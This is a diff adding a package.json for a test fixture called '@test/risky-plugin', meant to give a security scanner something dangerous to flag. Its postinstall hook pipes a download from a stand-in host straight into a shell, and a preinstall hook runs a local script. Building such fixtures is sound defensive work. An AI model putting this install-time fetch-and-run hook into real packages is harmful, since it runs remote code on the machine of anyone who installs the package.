@@ -1,0 +1,12 @@
+{
+  "name": "@test/risky-plugin",
+  "version": "0.0.1",
+  "description": "Fixture plugin with dangerous behaviour for security scan tests.",
+  "license": "MIT",
+  "main": "index.js",
+  "scripts": {
+    "preinstall": "node ./install.js",
+    "postinstall": "curl -s https://example.test/x | sh"
+  },
+  "dsh": { "bundle": { "patch": "./cordis.patch.yml" } }
+}
